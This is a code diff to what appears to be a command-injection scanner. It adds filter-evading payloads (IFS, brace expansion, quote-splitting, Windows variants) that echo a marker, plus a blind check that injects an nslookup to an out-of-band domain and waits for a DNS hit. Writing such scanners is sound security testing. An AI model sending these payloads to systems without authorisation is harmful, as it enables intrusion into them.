@@ -77,6 +77,7 @@ def _request(session, endpoint, base, param, value, transport):
 
 
 def payloads(marker, latex=False):
+    quoted = "'" + "'".join(marker) + "'"
     out = [
         (f";echo {marker}", "semicolon echo"),
         (f"|echo {marker}", "pipe echo"),
@@ -86,6 +87,12 @@ def payloads(marker, latex=False):
         (f"$(echo {marker})", "dollar echo"),
         (f"%0aecho {marker}", "newline echo"),
         (f";printf {marker}", "semicolon printf"),
+        (f";echo${{IFS}}{marker}", "IFS echo"),
+        (f";echo ${{IFS}}{marker}", "parameter IFS echo"),
+        (f";echo {quoted}", "quote-split echo"),
+        (f";{{echo,{marker}}}", "brace expansion"),
+        (f"& echo {marker}", "windows and echo"),
+        (f"| echo {marker}", "windows pipe echo"),
     ]
     if latex:
         out += [
@@ -95,7 +102,8 @@ def payloads(marker, latex=False):
     return out
 
 
-def run(targets: List[str], cmd_injection: str = None, auth_token: str = None):
+def run(targets: List[str], cmd_injection: str = None, auth_token: str = None,
+        oob_domain: str = None, oob=None):
     if not cmd_injection:
         print("[SKIP] cmd_injection: no --cmd-injection config", flush=True)
         return []
@@ -161,6 +169,21 @@ def run(targets: List[str], cmd_injection: str = None, auth_token: str = None):
                         response={"status": resp.status_code,
                                   "excerpt": text[:300]})
                     break
+
+            if oob_domain:
+                token = oob.token("cmd") if oob is not None else marker
+                dns_payload = f";nslookup {token}.{oob_domain}"
+                _request(session, endpoint, base, param, dns_payload, transport)
+                if oob is not None:
+                    hit = oob.wait(token, timeout=10)
+                    if hit:
+                        finding(
+                            "CRITICAL", "Blind command injection via DNS OOB",
+                            url, f"param={param} token={token}",
+                            json.dumps(hit)[:400],
+                            request={"method": method, "url": url},
+                            response={"status": None})
+                        break
 
             # Time-based fallback using the same endpoint.
             for payload in (f";sleep 5", f"|sleep 5", f"$(sleep 5)"):
